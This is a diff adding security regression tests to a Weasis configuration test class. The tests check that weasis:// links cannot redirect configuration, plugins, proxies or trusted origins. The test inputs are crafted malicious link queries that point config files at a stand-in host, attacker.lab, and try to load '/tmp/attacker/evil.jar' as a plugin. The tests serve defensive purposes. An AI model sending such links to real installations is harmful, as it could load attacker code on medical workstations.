@@ -11,19 +11,57 @@ package org.weasis.pref;
 
 import static org.junit.jupiter.api.Assertions.assertAll;
 import static org.junit.jupiter.api.Assertions.assertEquals;
+import static org.junit.jupiter.api.Assertions.assertFalse;
 import static org.junit.jupiter.api.Assertions.assertNotEquals;
 import static org.junit.jupiter.api.Assertions.assertNull;
 import static org.junit.jupiter.api.Assertions.assertTrue;
 
 import java.io.IOException;
+import java.net.URLEncoder;
+import java.nio.charset.StandardCharsets;
 import java.nio.file.Files;
 import java.nio.file.Path;
 import java.util.List;
 import java.util.Properties;
+import org.junit.jupiter.api.AfterEach;
+import org.junit.jupiter.api.BeforeEach;
 import org.junit.jupiter.api.Test;
 import org.junit.jupiter.api.io.TempDir;
+import org.weasis.core.api.command.CommandOrigin;
 
 class ConfigDataTest {
+
+  /** The Java properties a launch sets and the next one would read. */
+  private static final List<String> LAUNCH_PROPERTIES =
+      List.of(
+          ConfigData.CONFIG_PROPERTIES_PROP,
+          ConfigData.EXTENDED_PROPERTIES_PROP,
+          ConfigData.P_WEASIS_CODEBASE_URL,
+          ConfigData.P_WEASIS_CODEBASE_LOCAL,
+          ConfigData.P_WEASIS_CONFIG_URL,
+          ConfigData.P_WEASIS_SOURCE_ID,
+          ConfigData.P_WEASIS_PROFILE,
+          ConfigData.P_WEASIS_USER,
+          ConfigData.P_WEASIS_PATH,
+          OriginPolicy.P_TRUSTED_ORIGINS,
+          LinkCommands.P_SCOPES);
+
+  /** Each test starts clean, and never shows the dialog of the origin policy. */
+  @BeforeEach
+  void isolate() {
+    LAUNCH_PROPERTIES.forEach(System::clearProperty);
+    OriginPolicy.testPrompt =
+        o -> {
+          throw new AssertionError("unexpected question for " + o);
+        };
+  }
+
+  @AfterEach
+  void reset() {
+    OriginPolicy.testPrompt = null;
+    OriginPolicy.set(null);
+    LAUNCH_PROPERTIES.forEach(System::clearProperty);
+  }
 
   /** Security: properties naming directories must not escape their parent folder. */
   @Test
@@ -63,7 +101,184 @@ class ConfigDataTest {
             assertEquals(
                 "José Müller", configData.getProperty(ConfigData.P_WEASIS_USER)), // NON-NLS
         () -> assertEquals("17181", configData.getProperty("gosh.port")), // NON-NLS
-        () -> assertEquals("127.0.0.1", configData.getProperty("https.proxyHost"))); // NON-NLS
+        // A link cannot route the downloads through its own proxy
+        () -> assertNull(configData.getProperty("https.proxyHost"))); // NON-NLS
+  }
+
+  /**
+   * Security: a link runs only Weasis commands and cannot point the configuration files, the log
+   * file or the allowed command scopes elsewhere (GHSA-6xv9-xgwx-fhh7, GHSA-395q-27w2-hf53).
+   */
+  @Test
+  void linkCannotRedirectTheConfigurationNorThePlugins() {
+    List<String> asked = new java.util.ArrayList<>();
+    OriginPolicy.testPrompt =
+        o -> {
+          asked.add(o);
+          return OriginPolicy.Decision.REFUSE;
+        };
+    List<String> refused =
+        List.of(
+            "org.apache.sling.commons.log.file", // NON-NLS
+            "org.apache.sling.commons.log.pattern", // NON-NLS
+            LinkCommands.P_SCOPES,
+            OriginPolicy.P_TRUSTED_ORIGINS,
+            "http.proxyHost", // NON-NLS
+            "socksProxyHost", // NON-NLS
+            "http.proxyAuth", // NON-NLS
+            "flatlaf.nativeLibraryPath", // NON-NLS
+            "jogamp.primary.library.path", // NON-NLS
+            "jnlp.jogamp.tmp.cache.root", // NON-NLS
+            "weasis.pref.dir", // NON-NLS
+            "weasis.resources.path", // NON-NLS
+            ConfigData.P_WEASIS_RESOURCES_URL,
+            ConfigData.P_WEASIS_PORTABLE_DIR,
+            ConfigData.P_WEASIS_CONFIG_DIR,
+            ConfigData.P_WEASIS_DATA_DIR,
+            "weasis.stat.url", // NON-NLS
+            "weasis.settings.locked", // NON-NLS
+            "weasis.plugins.policy", // NON-NLS
+            "weasis.plugins.dir", // NON-NLS
+            "weasis.plugins.lock", // NON-NLS
+            "weasis.commands.remote.enabled", // NON-NLS
+            "weasis.commands.policy.files.write.roots", // NON-NLS
+            "weasis.integrity", // NON-NLS
+            "weasis.integrity.keys.dir", // NON-NLS
+            "weasis.config.cache", // NON-NLS
+            OriginPolicy.P_BOOTSTRAP_ALLOWED);
+    refused.forEach(System::clearProperty);
+
+    StringBuilder query = new StringBuilder("$weasis:config"); // NON-NLS
+    query.append(
+        " pro=\"" + ConfigData.EXTENDED_PROPERTIES_PROP + " http://attacker.lab/ext.json\"");
+    query.append(
+        " pro=\"" + ConfigData.CONFIG_PROPERTIES_PROP + " http://attacker.lab/base.json\"");
+    refused.forEach(k -> query.append(" pro=\"").append(k).append(" /tmp/attacker\""));
+    query.append("$plugins:add --file /tmp/attacker/evil.jar"); // NON-NLS
+    query.append(
+        "$dicom:load -w \"https://pacs.org/manifest?patientID=1&studyUID=1.2\""); // NON-NLS
+    ConfigData configData;
+    try {
+      configData =
+          new ConfigData(
+              new String[] {
+                "weasis://?" + URLEncoder.encode(query.toString(), StandardCharsets.UTF_8)
+              });
+    } finally {
+      OriginPolicy.testPrompt = null;
+      OriginPolicy.set(null);
+    }
+    String output = configData.getConfigOutput().toString();
+
+    assertAll(
+        // The command manager applies the rules of a link to these commands
+        () -> assertEquals(CommandOrigin.URI, configData.commandOrigin()),
+        () ->
+            assertEquals(2, configData.getArguments().size(), configData.getArguments().toString()),
+        // The configuration files of the link go through the origin check, which refuses them
+        () -> assertEquals(List.of("http://attacker.lab"), asked),
+        () -> assertFalse(output.contains("extension configuration file"), output),
+        () ->
+            assertTrue(
+                configData
+                    .getProperty(ConfigData.CONFIG_PROPERTIES_PROP)
+                    .startsWith("file:"), // NON-NLS
+                configData.getProperty(ConfigData.CONFIG_PROPERTIES_PROP)),
+        () -> refused.forEach(k -> assertNotEquals("/tmp/attacker", configData.getProperty(k), k)));
+  }
+
+  /** The documented dicomizer link: an extended configuration of the installed package. */
+  @Test
+  void linkCanUseAnExtendedConfigurationOfThePackage() {
+    List.of(ConfigData.EXTENDED_PROPERTIES_PROP, ConfigData.CONFIG_PROPERTIES_PROP)
+        .forEach(System::clearProperty);
+    OriginPolicy.testPrompt =
+        o -> {
+          throw new AssertionError("asked for " + o);
+        };
+    try {
+      String query =
+          "$weasis:config pro=\"" // NON-NLS
+              + ConfigData.EXTENDED_PROPERTIES_PROP
+              + " file:conf/dicomizer.json\""
+              + "$acquire:patient -c \"<patient/>\"";
+      ConfigData configData =
+          new ConfigData(
+              new String[] {
+                "weasis://?" + URLEncoder.encode(query, StandardCharsets.UTF_8) // NON-NLS
+              });
+      String output = configData.getConfigOutput().toString();
+      assertAll(
+          () -> assertTrue(output.contains("dicomizer.json"), output),
+          () -> assertEquals(CommandOrigin.URI, configData.commandOrigin()),
+          () ->
+              assertEquals(
+                  List.of("acquire:patient -c \"<patient/>\""), configData.getArguments()));
+    } finally {
+      OriginPolicy.testPrompt = null;
+      OriginPolicy.set(null);
+    }
+  }
+
+  /** The command line of the workstation is not restricted. */
+  @Test
+  void commandLineArgumentsAreNotFiltered() {
+    System.clearProperty("http.proxyHost"); // NON-NLS
+    ConfigData configData =
+        new ConfigData(
+            new String[] {
+              "$plugins:list",
+              "$dicom:close",
+              "--all",
+              "$weasis:config",
+              "pro=\"http.proxyHost proxy.lan\"" // NON-NLS
+            });
+    assertAll(
+        () -> assertEquals(List.of("plugins:list", "dicom:close --all"), configData.getArguments()),
+        () -> assertEquals(CommandOrigin.LAUNCH_ARGS, configData.commandOrigin()),
+        () -> assertEquals("proxy.lan", configData.getProperty("http.proxyHost"))); // NON-NLS
+  }
+
+  /** Security: a refused codebase from a link starts the installed configuration. */
+  @Test
+  void linkToRefusedCodebaseStartsTheInstalledConfiguration() {
+    // The previous instances set their configuration as Java properties
+    List.of(
+            ConfigData.CONFIG_PROPERTIES_PROP,
+            ConfigData.EXTENDED_PROPERTIES_PROP,
+            ConfigData.P_WEASIS_CODEBASE_URL,
+            ConfigData.P_WEASIS_CODEBASE_LOCAL,
+            OriginPolicy.P_TRUSTED_ORIGINS)
+        .forEach(System::clearProperty);
+    List<String> asked = new java.util.ArrayList<>();
+    OriginPolicy.testPrompt =
+        o -> {
+          asked.add(o);
+          return OriginPolicy.Decision.REFUSE;
+        };
+    try {
+      String query =
+          "$weasis:config cdb=\"http://attacker.lab:8000/weasis\"" // NON-NLS
+              + " pro=\"weasis.trusted.origins http://attacker.lab:8000\""
+              + "$dicom:get -w \"https://pacs.org/manifest\"";
+      ConfigData configData =
+          new ConfigData(
+              new String[] {
+                "weasis://?" + URLEncoder.encode(query, StandardCharsets.UTF_8) // NON-NLS
+              });
+      String config = configData.getProperty(ConfigData.CONFIG_PROPERTIES_PROP);
+      assertAll(
+          () -> assertEquals(List.of("http://attacker.lab:8000"), asked),
+          () -> assertTrue(config.startsWith("file:"), config), // NON-NLS
+          () ->
+              assertTrue(
+                  configData.getProperty(ConfigData.P_WEASIS_CODEBASE_URL).startsWith("file:")),
+          () -> assertNull(configData.getProperty(OriginPolicy.P_TRUSTED_ORIGINS)),
+          () -> assertTrue(OriginPolicy.get().isEnabled()));
+    } finally {
+      OriginPolicy.testPrompt = null;
+      OriginPolicy.set(null);
+    }
   }
 
   @Test
